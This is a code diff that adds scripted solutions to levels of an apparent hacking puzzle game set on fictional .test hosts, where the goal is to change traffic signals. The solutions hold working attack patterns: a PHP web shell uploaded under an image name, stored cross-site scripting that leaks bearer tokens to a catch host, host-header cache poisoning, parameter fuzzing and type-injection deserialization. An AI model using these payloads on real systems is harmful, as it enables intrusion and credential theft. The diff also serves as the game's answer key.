@@ -201,6 +201,41 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, 'together 5 curl -X POST http://tower.zarnitsa.test/vote');
     run(g, 'curl -d "signal=M-19&phase=EW" http://tower.zarnitsa.test/phase');
   },
+  windows: (g) => {
+    run(g, 'curl -d "name=me" http://permit.polyn.test/apply');
+    run(g, 'curl -d "number=1" http://permit.polyn.test/collect');
+    run(g, 'curl -d "permit=P-1&signal=M-07&phase=EW" http://permit.polyn.test/lights');
+  },
+  signboard: (g) => {
+    run(g, `curl -d "name=x.png.php&data=<?php system(\\$_GET['c']); ?>" http://shops.polyn.test/upload`);
+    run(g, 'curl "http://shops.polyn.test/photos/x.png.php?c=signalctl set M-25 NS"');
+  },
+  change: (g) => {
+    run(g, 'fuzz 001..100 curl -d "coins=0.006&n=FUZZ" http://toll.polyn.test/exchange');
+    run(g, 'curl -X POST http://toll.polyn.test/pass');
+    run(g, 'curl -d "signal=M-06&phase=NS" http://toll.polyn.test/lights');
+  },
+  guest: (g) => {
+    run(g, `curl -d 'name=trap&html=<script>fetch("http://api.polyn.test/me",{credentials:"include"})</script>' http://pages.test/new`);
+    run(g, 'curl -d "link=http://pages.test/trap" http://api.polyn.test/feedback');
+    g.vars.K = /steppe-\w+/.exec(run(g, 'curl http://catch.test/'))![0];
+    run(g, `curl -H "Authorization: Bearer $K" -d '{"phase":"EW"}' http://api.polyn.test/signals/M-25`);
+  },
+  plan: (g) => {
+    run(g, 'curl -H "X-Forwarded-Host: catch.test" -H "Cache-Control: no-cache" http://plan.polyn.test/today');
+    run(g, 'curl -X POST http://plan.polyn.test/wake');
+    g.vars.K = /cabinet-\w+/.exec(run(g, 'curl http://catch.test/'))![0];
+    run(g, 'curl -H "X-Key: $K" -d "signal=M-06&phase=EW" http://plan.polyn.test/lights');
+  },
+  baggage: (g) => {
+    run(g, `curl -d '{"@type":"polyn.SignalJob","signal":"M-30","phase":"NS"}' http://trips.polyn.test/load`);
+  },
+  customs: (g) => {
+    run(g, `curl -d 'name=list.html&data=<script>fetch("http://customs.polyn.test/me",{credentials:"include"})</script>' http://papers.polyn.test/upload`);
+    run(g, 'curl -d "name=list.html" http://papers.polyn.test/check');
+    g.vars.K = /seal-\w+/.exec(run(g, 'curl http://catch.test/'))![0];
+    run(g, `curl -H "Authorization: Bearer $K" -d '{"phase":"EW"}' http://customs.polyn.test/signals/M-13`);
+  },
   'choices/lamps': (g) => {
     run(g, `curl -X PUT -d '{"phase":"EW"}' http://lights.zaton.test/v1/signals/M-08`);
   },
